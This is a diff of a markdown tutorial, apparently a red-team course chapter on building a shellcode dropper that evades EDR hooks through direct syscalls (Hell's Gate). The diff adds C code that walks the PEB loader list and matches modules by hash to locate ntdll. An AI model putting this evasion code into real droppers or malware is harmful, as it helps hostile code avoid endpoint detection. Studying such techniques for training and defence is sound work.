@@ -26,5 +26,43 @@ In this tutorial the dynamic retrieval of SSNs will not be done via the Windows 
 | :---:      | ---              |
 | 2          | Use **x64dbg** to debug or analyse the dropper. <ul><li>What differences can you see between a dropper with hardcoded SSNs and a dropper that dynamically retrieves SSNs at runtime?</li></ul>                   |
 
+
+##Visual Studio
+
+### Walking the PEB and EAT parsing
+To dynamically get the (absolute) address of all the native functions we use in this code snippet, we first need to go through the Process Environment Block (PEB) and get the base address from ntdll.dll. This is done by the following code, which is already implemented in the code template.
+<details>
+<summary>Code</summary>
+    
+```C
+static HMODULE GetModule(DWORD myHash) {
+    HMODULE module;
+    INT_PTR peb = __readgsqword(0x60);
+    auto ldr = 0x18;
+    auto flink = 0x10;
+
+    auto Mldr = *(INT_PTR*)(peb + ldr);
+    auto M1flink = *(INT_PTR*)(Mldr + flink);
+    auto Mdl = (LDR_MODULE*)M1flink;
+    do {
+        Mdl = (LDR_MODULE*)Mdl->e[0].Flink;
+        if (Mdl->base != NULL) {
+
+            if (calcHashModule(Mdl) == myHash) {
+                break;
+            }
+        }
+    } while (M1flink != (INT_PTR)Mdl);
+
+    module = (HMODULE)Mdl->base;
+    return module;
+}     
+```
+     
+</details>
+
+
+
+
 ## Limitations
 Retrieving SSNs dynamically by combining walking the PEB and EAT parsing helps in the case of the EDR using user mode hooks on `GetModuleHandleA` and `GetProcAddress`, but in the case of the EDR hooks also e.g. `NtAllocateVirtualMemory`, `NtWriteVirtualMemory` etc. it runs into a limitation and the SSNs can't be retrieved any longer using this method. To solve this problem, in the next chapter we will take a look at Halos Gate, which is an evolution of Hell's Gate.
